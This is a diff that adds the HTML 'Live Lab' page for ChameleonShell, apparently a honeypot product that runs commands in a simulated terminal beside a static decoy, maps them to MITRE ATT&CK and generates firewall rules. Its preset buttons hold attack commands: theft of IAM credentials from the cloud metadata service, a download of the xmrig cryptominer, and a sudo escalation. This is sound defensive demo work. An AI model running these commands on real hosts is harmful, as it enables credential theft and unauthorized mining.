@@ -1,0 +1,279 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Live Lab // ChameleonShell</title>
+  <meta name="description" content="A terminal on the virtual host of ChameleonShell, with its file tree, the MITRE ATT&CK matrix and the firewall rules of every command.">
+  <meta name="theme-color" content="#07080A">
+
+  <link rel="icon" type="image/svg+xml" href="/assets/favicon.svg">
+  <link rel="apple-touch-icon" href="/assets/favicon.svg">
+  <link rel="stylesheet" href="/css/styles.css">
+</head>
+<body>
+
+  <!-- Navigation bar -->
+  <header class="site-header" role="banner">
+    <div class="container header-inner">
+      <a href="/" class="brand-wrapper" aria-label="ChameleonShell Homepage">
+        <img src="/assets/favicon.svg" alt="" class="brand-icon">
+        <span class="brand-title">CHAMELEONSHELL</span>
+        <span class="nav-status-dot"></span>
+      </a>
+
+      <nav aria-label="Main Navigation">
+        <ul class="nav-links">
+          <li><a href="/" class="nav-link">Platform</a></li>
+          <li><a href="/lab" class="nav-link active">Live Lab</a></li>
+          <li><a href="/architecture" class="nav-link">Architecture</a></li>
+          <li><a href="/benchmarks" class="nav-link">Benchmarks</a></li>
+        </ul>
+      </nav>
+
+      <div class="header-actions">
+        <button class="mobile-nav-toggle" id="mobile-nav-toggle" aria-label="Menu">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M4 8h16M4 16h16"/></svg>
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <!-- Navigation drawer on small screens -->
+  <div class="mobile-nav-drawer" id="mobile-nav-drawer">
+    <a href="/" class="nav-link">Platform</a>
+    <a href="/lab" class="nav-link active">Live Lab</a>
+    <a href="/architecture" class="nav-link">Architecture</a>
+    <a href="/benchmarks" class="nav-link">Benchmarks</a>
+  </div>
+
+  <!-- Structural Grid Overlay -->
+  <div class="structural-grid" aria-hidden="true"></div>
+
+  <main style="padding-top: calc(var(--header-height) + 2rem); padding-bottom: 6rem;">
+    <!-- Lab Section 1: Side-by-Side Live Terminal & VST -->
+    <section class="section" id="terminal-section" style="padding-top: 1rem;">
+      <div class="container">
+        <div class="hero-meta-pill">LIVE LAB // ONE KEYBOARD, TWO HOSTS</div>
+        <h1 class="section-heading">Live Side-by-Side Terminal Lab</h1>
+        <p class="section-subheading">
+          Type any Linux command. The left terminal is the engine with its state tree. The right one is a table of fixed answers, the simplest kind of decoy. Every answer on this page is computed when you ask for it.
+        </p>
+        <p id="engine-status" role="status" style="font-family: var(--font-mono); font-size: 0.75rem; color: var(--accent-emerald); margin: -1rem 0 1.5rem;"></p>
+
+        <!-- Preset Attack Scenarios Bar -->
+        <div class="preset-scenarios-bar crosshair">
+          <span class="preset-title">Select Scenario:</span>
+          <button class="preset-btn" data-cmd="TOKEN=$(curl -s -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 60'); curl -s -H &quot;X-aws-ec2-metadata-token: $TOKEN&quot; http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-eks-worker-nodes-role">Cloud Role Credentials</button>
+          <button class="preset-btn" data-cmd="wget http://203.0.113.4/bins/xmrig -O /tmp/xmrig &amp;&amp; chmod +x /tmp/xmrig &amp;&amp; ls -la /tmp">Miner Download</button>
+          <button class="preset-btn" data-cmd="cat /proc/uptime &amp;&amp; uptime &amp;&amp; date">Clock Check</button>
+          <button class="preset-btn" data-cmd="echo 'admin_token=pwned' &gt; /tmp/token.txt &amp;&amp; cat /tmp/token.txt &amp;&amp; sha256sum /tmp/token.txt">State Check</button>
+          <button class="preset-btn" data-cmd="sudo -l &amp;&amp; sudo su">Privilege Escalation</button>
+          <button class="preset-btn" id="lab-reset-btn" style="margin-left: auto;">[NEW HOST]</button>
+        </div>
+
+        <!-- Side-by-Side Terminals -->
+        <div class="lab-split-wrapper" style="margin-top: 1.5rem;">
+          <!-- The engine -->
+          <div class="terminal-card active-cs crosshair">
+            <div class="terminal-header">
+              <div class="terminal-title-group">
+                <span class="badge-tag volt">CHAMELEONSHELL ENGINE</span>
+                <span>ip-172-31-18-42</span>
+              </div>
+              <div>
+                <span>Last command: <strong id="cs-latency-badge" style="color: var(--accent-emerald);">none</strong></span>
+              </div>
+            </div>
+            <div class="terminal-body" id="cs-terminal-body">
+              <div class="term-line-output meta">Ubuntu 22.04.5 LTS, kernel 6.8.0-1015-aws. Files, processes, users and clocks stay as you leave them.</div>
+            </div>
+            <div class="terminal-input-bar">
+              <span class="terminal-prompt-label" id="cs-prompt-label" style="white-space: pre;">ubuntu@ip-172-31-18-42:~$ </span>
+              <input type="text" id="terminal-cmd-input" class="terminal-cmd-input" placeholder="ls -la, ps aux, docker ps ..." aria-label="Command for both terminals" autocomplete="off" spellcheck="false">
+            </div>
+          </div>
+
+          <!-- The table of fixed answers -->
+          <div class="terminal-card crosshair">
+            <div class="terminal-header">
+              <div class="terminal-title-group">
+                <span class="badge-tag slate">STATIC TABLE</span>
+                <span>svr04</span>
+              </div>
+              <div>
+                <span>Last command: <strong id="static-latency-badge" style="color: var(--text-secondary);">none</strong></span>
+              </div>
+            </div>
+            <div class="terminal-body" id="static-terminal-body">
+              <div class="term-line-output meta">Fixed answers without any state. The comparison with a real Cowrie is on the benchmark page.</div>
+            </div>
+            <div class="terminal-input-bar">
+              <span class="terminal-prompt-label" id="static-prompt-label" style="color: var(--text-secondary); white-space: pre;">root@svr04:~# </span>
+              <span style="font-family: var(--font-mono); font-size: 0.8125rem; color: var(--text-muted);">(gets the same commands)</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- Virtual State Tree Explorer Drawer -->
+        <div class="vst-explorer-card crosshair">
+          <div style="display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid var(--border-hairline); padding-bottom: 0.75rem; margin-bottom: 0.75rem;">
+            <span style="font-family: var(--font-mono); font-size: 0.75rem; color: var(--accent-volt); font-weight: 600;">[VIRTUAL STATE TREE // CHANGES ARE MARKED]</span>
+            <span id="vst-node-count" style="font-family: var(--font-mono); font-size: 0.6875rem; color: var(--text-muted);"></span>
+          </div>
+          <div class="vst-tree-view" id="vst-tree-view" style="white-space: pre; overflow-x: auto;"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Lab Section 2: Real-Time MITRE ATT&CK Matrix & Rule Synthesizer -->
+    <section class="section" id="mitre-section">
+      <div class="container">
+        <span class="section-tag">Classification and Rules</span>
+        <h2 class="section-heading">MITRE ATT&amp;CK Matrix &amp; Firewall Rules</h2>
+        <p class="section-subheading">
+          Every command is mapped to Enterprise ATT&amp;CK v16. When it contains something that a firewall can match, such as an address, a path or a tool, it also gets a rule for Snort 3, ModSecurity, nftables and iptables. Select a technique to read what it means.
+        </p>
+
+        <div class="mitre-layout-grid">
+          <!-- Tactics Heatmap Matrix -->
+          <div class="mitre-matrix-card crosshair">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem; border-bottom: 1px solid var(--border-hairline); padding-bottom: 0.75rem;">
+              <span style="font-family: var(--font-mono); font-size: 0.8125rem; font-weight: 600;">ENTERPRISE ATT&amp;CK v16</span>
+              <div style="display: flex; align-items: center; gap: 1rem;">
+                <span style="font-family: var(--font-mono); font-size: 0.75rem; color: var(--text-muted);">RISK SCORE:</span>
+                <span id="mitre-risk-score-val" style="font-family: var(--font-mono); font-size: 0.9375rem; font-weight: 700; color: var(--accent-volt);">0.0 / 100</span>
+              </div>
+            </div>
+            <div class="preloader-bar-bg" style="margin-bottom: 1.5rem; height: 6px;">
+              <div id="mitre-risk-score-bar" style="width: 0%; height: 100%; background: var(--accent-volt); transition: width 300ms ease;"></div>
+            </div>
+
+            <div class="mitre-tactics-row" id="mitre-tactics-grid"></div>
+          </div>
+
+          <!-- Active Defense Rule Synthesizer Console -->
+          <div class="rule-synthesizer-card crosshair">
+            <div class="rule-tab-nav">
+              <button class="rule-tab-btn active" data-format="snort3">Snort 3</button>
+              <button class="rule-tab-btn" data-format="modsecurity">ModSecurity</button>
+              <button class="rule-tab-btn" data-format="nftables">nftables, iptables</button>
+            </div>
+            <div class="rule-display-box" id="rule-display-box"># Run a command in the lab above, or select a technique in the matrix.</div>
+            <button class="copy-rule-btn" id="copy-rule-btn">COPY RULE</button>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Lab Section 3: Automated Botnet Campaigns & Asciinema Replay -->
+    <section class="section" id="botnet-section">
+      <div class="container">
+        <span class="section-tag">Attack Campaigns</span>
+        <h2 class="section-heading">Six Scripted Intrusions &amp; Their Recordings</h2>
+        <p class="section-subheading">
+          Each campaign runs on a host of its own, so it does not change yours. The recording is an asciicast v2 file, the format that asciinema plays.
+        </p>
+
+        <div class="two-columns">
+          <!-- Campaign Runner Card -->
+          <div class="terminal-card crosshair" style="min-height: auto; padding: 1.5rem;">
+            <span style="font-family: var(--font-mono); font-size: 0.8125rem; font-weight: 600; color: var(--accent-volt); margin-bottom: 0.75rem; display: block;">[CAMPAIGN]</span>
+            <p style="font-size: 0.8125rem; color: var(--text-secondary); margin-bottom: 1.25rem;">
+              Run every command of a campaign and light up the techniques it uses:
+            </p>
+            <div style="display: flex; gap: 0.75rem; margin-bottom: 1.25rem;">
+              <select id="campaign-select-list" aria-label="Campaign" style="flex: 1; min-width: 0; background: var(--bg-graphite); border: 1px solid var(--border-hairline); color: var(--text-primary); font-family: var(--font-mono); font-size: 0.8125rem; padding: 0.6rem;">
+                <option value="alpha" data-metric="option.alpha">Campaign Alpha: Cryptominer Dropper (15 commands)</option>
+                <option value="bravo" data-metric="option.bravo">Campaign Bravo: Instance Metadata to Object Storage (16 commands)</option>
+                <option value="charlie" data-metric="option.charlie">Campaign Charlie: Privilege Escalation and Hash Theft (20 commands)</option>
+                <option value="delta" data-metric="option.delta">Campaign Delta: Service Account Theft and Container Survey (15 commands)</option>
+                <option value="echo" data-metric="option.echo">Campaign Echo: Encoded Reverse Shell and Trace Removal (15 commands)</option>
+                <option value="foxtrot" data-metric="option.foxtrot">Campaign Foxtrot: Honeypot Fingerprinting (21 commands)</option>
+              </select>
+              <button class="btn-primary" id="run-campaign-btn">EXECUTE</button>
+            </div>
+            <div id="campaign-run-status" style="font-family: var(--font-mono); font-size: 0.75rem; color: var(--text-muted);">
+              Ready.
+            </div>
+          </div>
+
+          <!-- Asciinema Session Player Card -->
+          <div class="terminal-card crosshair" style="min-height: auto; padding: 1.5rem;">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.75rem;">
+              <span style="font-family: var(--font-mono); font-size: 0.8125rem; font-weight: 600; color: var(--accent-volt);">[RECORDING]</span>
+              <button class="preset-btn" id="replay-play-btn">[PLAY REPLAY]</button>
+            </div>
+            <div class="preloader-bar-bg" style="margin-bottom: 1rem; height: 3px;">
+              <div id="replay-progress-fill" style="width: 0%; height: 100%; background: var(--accent-emerald);"></div>
+            </div>
+            <div id="replay-terminal-display" style="background: #060709; border: 1px solid var(--border-hairline); font-family: var(--font-mono); font-size: 0.75rem; padding: 1rem; color: var(--text-primary); height: 200px; overflow-y: auto; white-space: pre-wrap;">Play the recording of the selected campaign.</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Lab Section 4: Validated Benchmarks Table -->
+    <section class="section" id="benchmarks-section">
+      <div class="container">
+        <span class="section-tag">Measured Side by Side</span>
+        <h2 class="section-heading">How It Compares</h2>
+        <p class="section-subheading">
+          The same commands over SSH on three hosts. Cowrie is the official image, version <span data-metric="cowrie.version">3.1.13</span>, and the Ubuntu server is a real one.
+        </p>
+
+        <div class="benchmark-table-wrapper crosshair">
+          <table class="benchmark-table">
+            <thead>
+              <tr>
+                <th>Measurement</th>
+                <th>Real Ubuntu 22.04</th>
+                <th>Cowrie</th>
+                <th>ChameleonShell</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><strong>Probes answered like a real host</strong></td>
+                <td><span data-metric="consistency.ubuntu">49 of 49</span></td>
+                <td><span data-metric="consistency.cowrie">34 of 49</span></td>
+                <td class="strong-volt"><span data-metric="consistency.engine">49 of 49</span></td>
+              </tr>
+              <tr>
+                <td><strong>Attack campaigns that reach their end</strong></td>
+                <td>Not applicable: no cloud account</td>
+                <td><span data-metric="campaigns.cowrie">0 of 6</span></td>
+                <td class="strong-volt"><span data-metric="campaigns.engine">6 of 6</span></td>
+              </tr>
+              <tr>
+                <td><strong>Median SSH round trip</strong></td>
+                <td><span data-metric="roundtrip.ubuntu">1.2 ms</span></td>
+                <td><span data-metric="roundtrip.cowrie">1.5 ms</span></td>
+                <td class="strong-volt"><span data-metric="roundtrip.engine">1.7 ms</span></td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+        <p style="margin-top: 1.25rem;"><a href="/benchmarks" class="btn-secondary" style="padding: 10px 18px; font-size: 0.75rem;">ALL MEASUREMENTS AND THEIR LIMITS &rarr;</a></p>
+      </div>
+    </section>
+  </main>
+
+  <!-- Footer -->
+  <footer class="site-footer" role="contentinfo">
+    <div class="container footer-bottom-bar">
+      <span>&copy; 2026 ChameleonShell Security Systems</span>
+      <ul class="footer-nav">
+        <li><a href="/privacy">Privacy Policy</a></li>
+        <li><a href="/terms">Terms of Service</a></li>
+      </ul>
+    </div>
+  </footer>
+
+  <script src="/js/engine.js"></script>
+  <script src="/js/interactive-honeypot-lab.js"></script>
+  <script src="/js/mitre-matrix-visualizer.js"></script>
+  <script src="/js/soc-session-replay.js"></script>
+  <script src="/js/app.js"></script>
+</body>
+</html>
